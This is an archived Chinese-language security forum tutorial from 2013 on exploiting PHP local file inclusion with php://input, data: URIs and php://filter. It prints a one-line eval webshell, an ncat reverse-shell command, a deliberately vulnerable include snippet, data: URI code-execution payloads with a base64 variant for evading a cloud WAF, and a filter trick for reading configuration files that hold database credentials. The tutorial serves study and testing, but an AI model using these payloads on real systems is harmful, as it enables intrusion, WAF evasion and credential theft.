@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>php://input，php://filter，data URI schema的那些事</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>php://input，php://filter，data URI schema的那些事</h1>
+
+<div class="meta">
+
+作者：妖妖灵
+
+<br>
+
+发布时间：2013-10-23 04:38:47
+
+<br>
+
+浏览：4576
+
+&nbsp;&nbsp;
+
+评论：13
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">php://input，php://filter，data URI schema的那些事</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-10-23 04:38:47</span>
+<span class="meta_comments"><a href="articles-24626.html#comments">13</a></span>
+                        <span class="meta_author"><a href="members-profile-5857.html" title="妖妖灵" rel="author" class="article-meta-data"><i class="fa fa-user"></i>妖妖灵</a></span>
+                        <span class="meta_eyes">4576</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+感谢 <a href="https://www.t00ls.com/space-uid-5872.html" target="_blank"><span style="color:#ED7E13">@t00ls管理团队01</span></a> 把内容贴出来，劳动成果是他的。<br>
+<br>
+<strong><font size="4">一、php://input一句话木马</font></strong><br>
+在调研dedecms的历史漏洞时，发现了dedecms安装文件曾经出过被植入后门的漏洞（SSV-ID站点include目录下shopcar.class.php文件被植入一句话木马）<div id="code5"><pre><code>@eval(file_get_contents('php://input'))</code></pre></div>我是个十足的php菜鸟，只有用到的时候才会去查查语法书，对php://input也只是有点印象而已，于是用脚本phpinput.php,配合firefox Hackbar插件测试了一下php://input的功能<div id="code0"><pre><code class="php">&lt;?php<br>
+$data=file_get_contents('php://input');<br>
+echo $data."&lt;br/&gt;";<br>
+//@eval(file_get_contents('php://input'))<br>
+?&gt;</code></pre></div>发现php://input是用来接收post数据（这里有<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fphp.net%2Fmanual%2Fzh%2Fwrappers.php.php" target="_blank">php://input</a>的介绍）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/1310231140d61749291222c4e5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/1310231140d61749291222c4e5.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+注释掉phpinput.php的打印语句<div id="code1"><pre><code class="php">&lt;?php @eval(file_get_contents('php://input'))?&gt;</code></pre></div>使用firefox的hackbar提交上图显示的post data<div id="code6"><pre><code>system('ncat -e /bin/bash localhost 1234');</code></pre></div>测试了一下nc反弹shell的利用，成功<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/13102311400a6333ee528c6e94.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/13102311400a6333ee528c6e94.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+看来，只要构造了合适的POST数据，就能达到getshell的目的。<br>
+<br>
+<strong><font size="4">二、php://input将文件包含漏洞变成代码执行漏洞</font></strong><br>
+顿时觉得php://input好神奇，于是进一步搜索它还能发挥哪些作用。<br>
+<br>
+在这里感谢Casperkid大牛的文章《<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhi.baidu.com%2Fcasperkid%2Fitem%2F2baf952b13a9cd0e76272cb0" target="_blank">php LFI读php文件源码以及直接post webshell</a>》，我才知道文件包含可以这样深入。<br>
+<br>
+接下来，演示TA是如何将文件包含漏洞转变成代码执行的漏洞。方法参考<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzerofreak.blogspot.jp%2F2012%2F04%2Flfi-exploitation-via-phpinput-shelling.html" target="_blank">LFI exploitation via php://input</a><br>
+<br>
+首先看一段存在文件包含漏洞的代码<div id="code2"><pre><code class="php">&lt;?php @include($_GET["file"])?&gt;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/131023114012c920a5e7c8c552.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/131023114012c920a5e7c8c552.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+我们使用php://input，将执行代码通过Firefox 的hackbar 在POST data中提交<div id="code3"><pre><code class="php">&lt;?php system('ifconfig');?&gt;</code></pre></div>看，文件包含漏洞变成代码执行漏洞了<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/13102311401e439ce61122b416.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/13102311401e439ce61122b416.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+<strong><font size="4"> 三、data URI schema将文件包含漏洞变成代码执行漏洞并绕过360网站卫士的WAF</font></strong><br>
+<br>
+那还有哪些办法，可以同样做到代码执行呢，Casperkid大牛的文章中提到，<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fen.wikipedia.org%2Fwiki%2FData_URI_scheme" target="_blank">data URI schema</a>的使用就可以达到这样的效果。<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fen.wikipedia.org%2Fwiki%2FData_URI_scheme" target="_blank">data URI schema</a>，我曾经在做钓鱼的练习中，将攻击代码生成这种格式并配合短地址转换来生成恶意url，见《<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdanqingdani.blog.163.com%2Fblog%2Fstatic%2F186094195201332723950108%2F" target="_blank">利用iframe URI钓鱼</a>》，但没想到可以用在文件包含漏洞中。<br>
+<br>
+接下来演示如何实施。<br>
+<br>
+在实施的时候，我突然想到，文件包含漏洞，在读取php文件时，是不能显示文件内容的。<br>
+而很多情况，我们是急需读取PHP格式的配置文件，例如<br>
+dedecms数据库配置文件data/common.inc.php,<br>
+discuz全局配置文件config/config_global.php,<br>
+phpcms配置文件caches/configs/database.php<br>
+phpwind配置文件conf/database.php<br>
+wordpress配置文件wp-config.php<br>
+以便下一步渗透测试<br>
+<br>
+于是我写了一段读取指定文件FileInclude.php的代码<div id="code4"><pre><code class="php">&lt;?php system('cat /var/www/FileInclude.php')?&gt;</code></pre></div>然后将攻击代码转化成data:URI，<div id="code7"><pre><code>data:text/plain,&lt;?php system('cat /var/www/FileInclude.php')?&gt;</code></pre></div>运行，如下<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/1310231140907164fd4ba99891.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/1310231140907164fd4ba99891.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+ <br>
+注意，我们看到转化后的GET请求的参数中包含&lt;?的标记，在遇到有些WAF，包括云WAF（例如360网站卫士），就会将其视为攻击代码，阻挡下来。于是我们需要做一下编码处理<div id="code8"><pre><code>data:text/plain;base64,［攻击代码的base64编码］</code></pre></div>运行，如下<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/1310231140b7ec4588e7d70899.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/1310231140b7ec4588e7d70899.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+ <br>
+<strong><font size="4">四、php://filter在文件包含漏洞中的利用——读取php文件源码内容</font></strong><br>
+经过上面的操作，我们知道php://input与data:URI schema可以将文件包含漏洞变成代码执行漏洞从而getshell。接下来看看php://input的好基友php://filter能做什么呢<br>
+<br>
+参考<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fddxhunter.wordpress.com%2F2010%2F03%2F10%2Flfis-exploitation-techniques%2F" target="_blank">LFI's Exploitation Techniques</a>,我们可以采用<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.php.net%2Fmanual%2Fzh%2Fwrappers.php.php" target="_blank">php://filter</a>以base64编码的方式读取指定文件的内容<div id="code9"><pre><code>php://filter/read=convert.base64-encode/resource=［文件路径］</code></pre></div>下面演示通过php://filter读取本包含漏洞脚本的源码<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/1310231140d7c493538d0ad17a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/1310231140d7c493538d0ad17a.png" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+接下来只要将base64编码后的字符串通过base64解码就可得到PHP文件的源码了<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/1310231140ca6fab96edeb7b80.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/1310231140ca6fab96edeb7b80.png" class="size-full visible animated" width="426px"></a></div><br>
+<br>
+<br>
+参考：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fddxhunter.wordpress.com%2F2010%2F03%2F10%2Flfis-exploitation-techniques%2F" target="_blank">http://ddxhunter.wordpress.com/2010/03/10/lfis-exploitation-techniques/</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzerofreak.blogspot.jp%2F2012%2F04%2Flfi-exploitation-via-phpinput-shelling.html" target="_blank">http://zerofreak.blogspot.jp/2012/04/lfi-exploitation-via-phpinput-shelling.html</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhi.baidu.com%2Fqingsh4n%2Fitem%2F92ffa87281e7ee226cc37cc7" target="_blank">http://hi.baidu.com/qingsh4n/item/92ffa87281e7ee226cc37cc7</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhi.baidu.com%2Fcasperkid%2Fitem%2F2baf952b13a9cd0e76272cb0" target="_blank">http://hi.baidu.com/casperkid/item/2baf952b13a9cd0e76272cb0</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.php.net%2Fmanual%2Fzh%2Fwrappers.php.php" target="_blank">http://www.php.net/manual/zh/wrappers.php.php</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/58/57_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5857.html"><span>妖妖灵</span></a><span class="posts">106篇文章</span><span class="posts">1890篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
